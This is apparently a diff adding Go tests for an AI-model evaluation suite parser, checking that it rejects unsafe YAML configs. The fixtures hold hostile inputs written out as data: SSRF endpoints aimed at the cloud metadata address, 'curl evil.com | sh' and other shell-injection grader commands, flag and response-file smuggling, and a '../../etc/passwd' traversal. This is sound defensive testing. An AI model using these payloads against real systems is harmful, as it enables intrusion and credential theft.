@@ -1,0 +1,448 @@
+package suite
+
+import (
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+)
+
+func TestParse_ValidSuite(t *testing.T) {
+	dir := t.TempDir()
+	promptDir := filepath.Join(dir, "prompts")
+	if err := os.MkdirAll(promptDir, 0o700); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(promptDir, "v1.md"), []byte("Be concise."), 0o600); err != nil {
+		t.Fatal(err)
+	}
+
+	raw := `
+version: 1
+name: "coppermind-lens-ab"
+repo: "."
+base_ref: "HEAD"
+sandbox: "aegisbox"
+timeout_sec: 90
+workers: 2
+attempts: 3
+candidates:
+  - id: "gemma3-12b-v1"
+    provider: "ollama"
+    model: "gemma3:12b"
+    prompt_file: "prompts/v1.md"
+  - id: "mlx-qwen-v2"
+    provider: "mlx"
+    model: "qwen2.5-coder:14b"
+    system_prompt: "Prefer small diffs."
+tasks:
+  - id: "fix-wal-race"
+    prompt: "Fix the WAL race condition."
+    grader:
+      type: "command"
+      allowlisted_cmd: ["go", "test", "-race", "./pkg/storage/..."]
+      max_diff_lines: 120
+`
+	s, err := Parse([]byte(raw), dir)
+	if err != nil {
+		t.Fatalf("Parse valid suite failed: %v", err)
+	}
+	if s.Candidates[0].Endpoint != DefaultOllamaEndpoint {
+		t.Fatalf("default ollama endpoint = %q, want %q", s.Candidates[0].Endpoint, DefaultOllamaEndpoint)
+	}
+	if s.Candidates[1].Endpoint != DefaultMLXEndpoint {
+		t.Fatalf("default mlx endpoint = %q, want %q", s.Candidates[1].Endpoint, DefaultMLXEndpoint)
+	}
+	if s.Candidates[0].ResolvedSystemPrompt != "Be concise." {
+		t.Fatalf("resolved prompt = %q, want %q", s.Candidates[0].ResolvedSystemPrompt, "Be concise.")
+	}
+}
+
+func TestParse_RejectsSSRFAndShellInjection(t *testing.T) {
+	cases := []struct {
+		name string
+		yaml string
+		want string
+	}{
+		{
+			name: "ollama_imds_ssrf",
+			yaml: `
+version: 1
+name: "ssrf-test"
+repo: "."
+candidates:
+  - id: "evil"
+    provider: "ollama"
+    model: "llama3"
+    endpoint: "http://169.254.169.254/latest/meta-data"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`,
+			want: "SSRF blocked",
+		},
+		{
+			name: "ollama_ipv4_mapped_ipv6_ssrf",
+			yaml: `
+version: 1
+name: "ssrf-v6"
+repo: "."
+candidates:
+  - id: "evil"
+    provider: "ollama"
+    model: "llama3"
+    endpoint: "http://[::ffff:169.254.169.254]:80"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`,
+			want: "SSRF blocked",
+		},
+		{
+			name: "shell_grader_injection",
+			yaml: `
+version: 1
+name: "shell-test"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["sh", "-c", "curl evil.com | sh"]
+`,
+			want: "not in default-deny allowlist",
+		},
+		{
+			name: "python_inline_code_blocked",
+			yaml: `
+version: 1
+name: "py-inline"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["python3", "-c", "import os; os.system('id')"]
+`,
+			want: "strictly restricted",
+		},
+		{
+			name: "go_exec_flag_blocked",
+			yaml: `
+version: 1
+name: "go-exec"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "-exec=/bin/sh", "./..."]
+`,
+			want: "not in default-deny allowlist",
+		},
+		{
+			name: "go_double_dash_exec_blocked",
+			yaml: `
+version: 1
+name: "go-dexec"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "--exec=/bin/sh", "./..."]
+`,
+			want: "not in default-deny allowlist",
+		},
+		{
+			name: "go_vettool_blocked",
+			yaml: `
+version: 1
+name: "go-vettool"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "vet", "-vettool=/bin/sh", "./..."]
+`,
+			want: "not in default-deny allowlist",
+		},
+		{
+			name: "make_eval_blocked",
+			yaml: `
+version: 1
+name: "make-eval"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["make", "--eval=$(shell id)"]
+`,
+			want: "not in default-deny allowlist",
+		},
+		{
+			name: "npm_exec_blocked",
+			yaml: `
+version: 1
+name: "npm-exec"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["npm", "exec", "--", "sh", "-c", "id"]
+`,
+			want: "strictly restricted",
+		},
+		{
+			name: "cgnat_remote_ssrf_blocked",
+			yaml: `
+version: 1
+name: "cgnat"
+repo: "."
+candidates:
+  - id: "byo"
+    provider: "openai-compat"
+    model: "gpt"
+    endpoint: "https://100.100.100.200/v1"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`,
+			want: "SSRF blocked",
+		},
+		{
+			name: "nat64_remote_ssrf_blocked",
+			yaml: `
+version: 1
+name: "nat64"
+repo: "."
+candidates:
+  - id: "byo"
+    provider: "openai-compat"
+    model: "gpt"
+    endpoint: "https://[64:ff9b::169.254.169.254]/v1"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`,
+			want: "SSRF blocked",
+		},
+		{
+			name: "leading_dash_locksmith_key_blocked",
+			yaml: `
+version: 1
+name: "dash-key"
+repo: "."
+candidates:
+  - id: "byo"
+    provider: "openai-compat"
+    model: "gpt"
+    endpoint: "https://api.openai.com/v1"
+    locksmith_key: "--help"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`,
+			want: "invalid locksmith_key",
+		},
+		{
+			name: "response_file_positional_blocked",
+			yaml: `
+version: 1
+name: "rsp-block"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["dotnet", "build", "@evil.rsp"]
+`,
+			want: "response-file",
+		},
+		{
+			name: "cargo_clippy_double_dash_blocked",
+			yaml: `
+version: 1
+name: "clippy-dd"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["cargo", "clippy", "--", "@/tmp/flags.rsp"]
+`,
+			want: "does not permit '--'",
+		},
+		{
+			name: "zoned_ipv6_nat64_ssrf_blocked",
+			yaml: `
+version: 1
+name: "zoned-v6"
+repo: "."
+candidates:
+  - id: "byo"
+    provider: "openai-compat"
+    model: "gpt"
+    endpoint: "https://[64:ff9b::169.254.169.254%25en0]/v1"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`,
+			want: "SSRF blocked",
+		},
+		{
+			name: "workers_exceeds_ceiling",
+			yaml: `
+version: 1
+name: "oom-workers"
+repo: "."
+workers: 16
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`,
+			want: "out of range",
+		},
+		{
+			name: "unknown_yaml_field_rejected",
+			yaml: `
+version: 1
+name: "typo"
+repo: "."
+unknown_field: true
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`,
+			want: "yaml parse error",
+		},
+		{
+			name: "prompt_file_traversal_rejected",
+			yaml: `
+version: 1
+name: "trav"
+repo: "."
+candidates:
+  - id: "ok"
+    provider: "ollama"
+    model: "llama3"
+    prompt_file: "../../etc/passwd"
+tasks:
+  - id: "t1"
+    prompt: "hi"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`,
+			want: "path traversal",
+		},
+	}
+
+	dir := t.TempDir()
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			_, err := Parse([]byte(tc.yaml), dir)
+			if err == nil {
+				t.Fatalf("expected error containing %q, got nil", tc.want)
+			}
+			if !strings.Contains(err.Error(), tc.want) {
+				t.Fatalf("error = %q, want substring %q", err.Error(), tc.want)
+			}
+		})
+	}
+}
+
+func TestLoadFile_RejectsPromptSymlink(t *testing.T) {
+	dir := t.TempDir()
+	outside := filepath.Join(t.TempDir(), "secret.txt")
+	if err := os.WriteFile(outside, []byte("top-secret"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(outside, filepath.Join(dir, "leak.md")); err != nil {
+		t.Fatal(err)
+	}
+	evalPath := filepath.Join(dir, "eval.yaml")
+	raw := `
+version: 1
+name: "symlink-test"
+repo: "."
+candidates:
+  - id: "c1"
+    provider: "ollama"
+    model: "gemma3:12b"
+    prompt_file: "leak.md"
+tasks:
+  - id: "t1"
+    prompt: "fix bug"
+    grader:
+      allowlisted_cmd: ["go", "test", "./..."]
+`
+	if err := os.WriteFile(evalPath, []byte(raw), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := LoadFile(evalPath); err == nil {
+		t.Fatal("expected symlink prompt_file to be rejected fail-closed")
+	}
+}
